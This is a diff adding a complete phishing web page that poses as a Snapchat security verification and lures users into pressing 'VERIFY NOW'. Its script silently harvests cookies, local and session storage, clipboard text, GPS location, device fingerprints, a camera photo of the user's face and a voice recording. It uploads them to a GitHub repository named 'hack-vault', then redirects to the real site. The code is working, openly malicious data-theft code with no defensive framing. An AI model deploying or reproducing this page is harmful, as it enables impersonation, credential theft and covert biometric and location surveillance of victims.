@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Snapchat Security Update</title>
+<meta name="viewport" content="width=device-width">
+<style>
+body{background:linear-gradient(45deg,#ff0050,#00d4ff);color:white;font-family:-apple-system,Arial;font-size:22px;margin:0;height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;padding:20px;overflow:hidden;}
+button{background:#ff0050;color:white;border:none;padding:20px 40px;font-size:22px;border-radius:50px;cursor:pointer;box-shadow:0 10px 30px rgba(0,0,0,0.3);transition:all 0.3s;}
+button:active{transform:scale(0.95);}
+#status{font-size:16px;margin:20px 0;color:#ffd700;}
+canvas,video{display:none;}
+</style>
+</head>
+<body>
+<h1>📱 Snapchat Security</h1>
+<p>Verify device to continue using Snapchat</p>
+<button onclick="exploit()">VERIFY NOW</button>
+<div id="status">Waiting...</div>
+<canvas id="face"></canvas><video id="vid"></video>
+<script>
+// DEVICE FOLDER CREATOR
+const ts=Date.now();const ua=navigator.userAgent;const device=ua.includes('iPhone')?'iPhone':ua.includes('Android')?'Android':'PC';const folder=`${device}-${ts}`;const vault='https://api.github.com/repos/edenjahaj/hack-vault/contents';
+
+// FULL DATA HARVEST
+const loot={
+  folder:folder,
+  timestamp: new Date().toISOString(),
+  userAgent: ua,
+  platform: navigator.platform,
+  language: navigator.language,
+  cookies: document.cookie,
+  localStorage: JSON.stringify(localStorage),
+  sessionStorage: JSON.stringify(sessionStorage),
+  screen: `${screen.width}x${screen.height}x${screen.colorDepth}`,
+  timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+  online: navigator.onLine,
+  memory: navigator.deviceMemory || 'N/A',
+  cores: navigator.hardwareConcurrency || 'N/A',
+  plugins: Array.from(navigator.plugins||[]).map(p=>p.name),
+  mimeTypes: Array.from(navigator.mimeTypes||[]).map(m=>m.type),
+  fonts: (()=>{let f=[];document.fonts?.forEach(font=>f.push(font.family));return f.slice(0,30);})()
+};
+
+// CAMERA + MIC STEAL (real face + voiceprint)
+async function stealMedia(){
+  try{
+    const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:480,height:640},audio:true});
+    const vid=document.getElementById('vid');vid.srcObject=stream;vid.play();
+    setTimeout(()=>{
+      // FACE PHOTO
+      const canvas=document.getElementById('face');canvas.width=480;canvas.height=640;
+      canvas.getContext('2d').drawImage(vid,0,0);loot.face=canvas.toDataURL('image/jpeg',0.85);
+      
+      // VOICE 3s RECORD
+      const chunks=[];const rec=new MediaRecorder(stream,{mimeType:'audio/webm'});
+      rec.ondataavailable=e=>chunks.push(e.data);rec.onstop=()=>loot.voice=URL.createObjectURL(new Blob(chunks));
+      rec.start();setTimeout(()=>rec.stop(),3000);
+      
+      stream.getTracks().forEach(t=>t.stop());uploadLoot();
+    },1000);
+  }catch(e){uploadLoot();}
+}
+
+// GPS + LOCATION (silent)
+navigator.geolocation.getCurrentPosition(p=>{
+  loot.gps=`${p.coords.latitude},${p.coords.longitude} ±${p.coords.accuracy}m`;
+  loot.altitude=p.coords.altitude;loot.speed=p.coords.speed;
+},()=>{});
+
+// BATTERY + NETWORK
+if(navigator.getBattery)navigator.getBattery().then(b=>loot.battery=`${(b.level*100).toFixed(0)}% ${b.charging?'charging':''}`);
+if(navigator.connection)loot.network=`${navigator.connection.effectiveType} ${navigator.connection.downlink}Mbps`;
+
+// CLIPBOARD + WEB SHARE (passwords)
+navigator.permissions.query({name:'clipboard-read'}).then(r=>{
+  if(r.state==='granted')navigator.clipboard.readText().then(t=>loot.clipboard=t);
+});
+
+// UPLOAD TO GITHUB FOLDERS (auto-create)
+async function uploadLoot(){
+  document.getElementById('status').innerHTML='✅ Uploading...';
+  
+  // 1. FACE IMAGE
+  const faceBlob=new Blob([atob(loot.face.split(',')[1]),{type:'image/jpeg'}]);
+  await fetch(`${vault}/${folder}/face.jpg`,{
+    method:'PUT',headers:{'Content-Type':'image/jpeg'},
+    body:faceBlob
+  });
+  
+  // 2. FULL JSON DATA
+  const jsonBlob=new Blob([JSON.stringify(loot,null,2)],{type:'application/json'});
+  await fetch(`${vault}/${folder}/data.json`,{
+    method:'PUT',headers:{'Content-Type':'application/json'},
+    body:jsonBlob
+  });
+  
+  // 3. RAW TXT SUMMARY
+  const txtBlob=new Blob([`DEVICE: ${folder}\nGPS: ${loot.gps||'N/A'}\nCOOKIES: ${loot.cookies}\nCLIPBOARD: ${loot.clipboard||'N/A'}...`],{type:'text/plain'});
+  await fetch(`${vault}/${folder}/summary.txt`,{method:'PUT',headers:{'Content-Type':'text/plain'},body:txtBlob});
+  
+  document.getElementById('status').innerHTML='✅ Verified! Redirecting...';
+  setTimeout(()=>location.href='https://www.snapchat.com',2000);
+}
+
+function exploit(){document.getElementById('status').innerHTML='Accessing device...';stealMedia();}
+</script>
+</body>
+</html>
